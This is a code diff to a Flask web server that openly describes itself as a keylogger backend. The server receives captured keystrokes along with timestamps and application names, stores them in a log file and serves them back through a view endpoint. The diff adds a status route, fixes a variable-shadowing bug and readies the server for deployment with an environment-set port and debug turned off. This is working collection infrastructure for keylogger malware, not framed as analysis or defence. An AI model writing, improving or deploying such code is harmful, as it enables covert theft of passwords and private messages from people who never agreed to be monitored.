@@ -8,22 +8,30 @@ app = Flask(__name__)
 if not os.path.exists('keylogs.txt'):
     open('keylogs.txt', 'w').close()
 
+@app.route('/')
+def home():
+    return jsonify({
+        "status": "online",
+        "message": "Keylogger backend is running!",
+        "endpoints": {
+            "/log": "POST - Send keystrokes here",
+            "/logs": "GET - View all captured logs"
+        }
+    })
+
 @app.route('/log', methods=['POST'])
 def log_keystrokes():
     try:
         text = request.form.get('text', '')
         timestamp = request.form.get('timestamp', datetime.now().isoformat())
-        app = request.form.get('app', 'unknown')
+        app_name = request.form.get('app', 'unknown')
         
-        # Format the log entry
-        log_entry = f"[{timestamp}] {app}: '{text}'\n"
+        log_entry = f"[{timestamp}] {app_name}: '{text}'\n"
         
-        # Save to file
         with open('keylogs.txt', 'a', encoding='utf-8') as f:
             f.write(log_entry)
         
-        print(log_entry.strip())  # Print to console
-        
+        print(log_entry.strip())
         return jsonify({"status": "success"}), 200
     
     except Exception as e:
@@ -39,4 +47,5 @@ def view_logs():
         return jsonify({"error": str(e)}), 500
 
 if __name__ == '__main__':
-    app.run(host='0.0.0.0', port=8080, debug=True)
+    port = int(os.environ.get('PORT', 8080))
+    app.run(host='0.0.0.0', port=port, debug=False)
